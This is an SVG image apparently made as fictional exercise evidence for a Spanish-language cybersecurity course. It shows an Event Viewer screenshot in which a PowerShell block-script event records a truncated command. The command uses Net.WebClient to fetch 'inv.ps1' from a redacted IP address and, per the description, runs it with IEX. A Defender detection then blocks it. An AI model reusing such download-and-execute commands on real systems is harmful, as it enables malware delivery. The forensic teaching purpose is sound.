@@ -1,0 +1,28 @@
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 900 402" width="900" height="402" role="img" aria-labelledby="t d">
+<title id="t">Registro de bloques de script de PowerShell (evento 4104)</title>
+<desc id="d">Visor de eventos, registro Microsoft-Windows-PowerShell/Operational, evento 4104 del 26/11/2026 a las 9:16:02 a. m. en CONTAB-02, usuario ELCIBAO\rnunez: Creando texto de bloque de script, con el comando decodificado que contiene IEX y la descarga desde una dirección IP (oculta en esta captura). A las 9:16:04, Microsoft Defender bloquea un script descargado (evento 1116) por comportamiento malicioso.</desc>
+<rect width="900" height="402" fill="#FFFFFF"/>
+<rect x="0" y="0" width="900" height="6" rx="0" fill="#CE1126" stroke="none" stroke-width="2"/>
+<rect x="0" y="6" width="900" height="4" rx="0" fill="#002D62" stroke="none" stroke-width="2"/>
+<text x="30" y="40.0" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="22" font-weight="bold" fill="#002D62" text-anchor="start" dominant-baseline="middle">Evidencia 3 · Visor de eventos</text>
+<text x="30" y="68.0" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="14" font-weight="normal" fill="#5A6B85" text-anchor="start" dominant-baseline="middle">La dirección se tapó en esta captura: descúbrela tú decodificando el comando</text>
+<rect x="20" y="86" width="860" height="282" rx="8" fill="#101826" stroke="#9AA7BB" stroke-width="1.2"/>
+<rect x="21" y="87" width="858" height="38" rx="7" fill="#EEF2F8" stroke="none" stroke-width="2"/>
+<text x="36" y="106.0" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="14" font-weight="normal" fill="#0F1B2D" text-anchor="start" dominant-baseline="middle">Visor de eventos · detalle</text>
+<line x1="788" y1="106" x2="798" y2="106" stroke="#0F1B2D" stroke-width="1.4"/>
+<rect x="816" y="100" width="11" height="11" rx="1" fill="none" stroke="#0F1B2D" stroke-width="1.4"/>
+<line x1="846" y1="100" x2="857" y2="111" stroke="#0F1B2D" stroke-width="1.4"/>
+<line x1="857" y1="100" x2="846" y2="111" stroke="#0F1B2D" stroke-width="1.4"/>
+<text x="36.0" y="148.0" font-family="'DejaVu Sans Mono', Menlo, Consolas, monospace" font-size="13.5" font-weight="normal" fill="#E6EDF5" text-anchor="start" dominant-baseline="middle">Registro: Microsoft-Windows-PowerShell/Operational</text>
+<text x="36.0" y="169.0" font-family="'DejaVu Sans Mono', Menlo, Consolas, monospace" font-size="13.5" font-weight="normal" fill="#E6EDF5" text-anchor="start" dominant-baseline="middle">Id. del evento: 4104   Fecha: 26/11/2026 9:16:02 a. m.   Equipo: CONTAB-02</text>
+<text x="36.0" y="190.0" font-family="'DejaVu Sans Mono', Menlo, Consolas, monospace" font-size="13.5" font-weight="normal" fill="#E6EDF5" text-anchor="start" dominant-baseline="middle">Usuario: ELCIBAO\rnunez</text>
+<text x="36.0" y="211.0" font-family="'DejaVu Sans Mono', Menlo, Consolas, monospace" font-size="13.5" font-weight="normal" fill="#E6EDF5" text-anchor="start" dominant-baseline="middle">Creando texto de bloque de script (1 de 1):</text>
+<rect x="28" y="221" width="844" height="21" rx="2" fill="#3A3410" stroke="none" stroke-width="2"/>
+<text x="36.0" y="232.0" font-family="'DejaVu Sans Mono', Menlo, Consolas, monospace" font-size="13.5" font-weight="normal" fill="#F2D16B" text-anchor="start" dominant-baseline="middle">$u='http://███.███.███.███/f/inv.ps1';$w=New-Object Net.WebClient;...</text>
+<text x="36.0" y="253.0" font-family="'DejaVu Sans Mono', Menlo, Consolas, monospace" font-size="13.5" font-weight="normal" fill="#E6EDF5" text-anchor="start" dominant-baseline="middle"></text>
+<text x="36.0" y="274.0" font-family="'DejaVu Sans Mono', Menlo, Consolas, monospace" font-size="13.5" font-weight="normal" fill="#E6EDF5" text-anchor="start" dominant-baseline="middle">Registro: Microsoft-Windows-Windows Defender/Operational</text>
+<text x="36.0" y="295.0" font-family="'DejaVu Sans Mono', Menlo, Consolas, monospace" font-size="13.5" font-weight="normal" fill="#E6EDF5" text-anchor="start" dominant-baseline="middle">Id. del evento: 1116   Fecha: 26/11/2026 9:16:04 a. m.</text>
+<text x="36.0" y="316.0" font-family="'DejaVu Sans Mono', Menlo, Consolas, monospace" font-size="13.5" font-weight="normal" fill="#E6EDF5" text-anchor="start" dominant-baseline="middle">Microsoft Defender Antivirus ha detectado malware u otro software</text>
+<text x="36.0" y="337.0" font-family="'DejaVu Sans Mono', Menlo, Consolas, monospace" font-size="13.5" font-weight="normal" fill="#E6EDF5" text-anchor="start" dominant-baseline="middle">potencialmente no deseado. Acción: bloqueado. Ruta: (script en memoria)</text>
+<text x="884" y="390.0" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="10" font-weight="normal" fill="#5A6B85" text-anchor="end" dominant-baseline="middle" font-style="italic">Evidencia ficticia creada para el curso · CYBERDO RD</text>
+</svg>
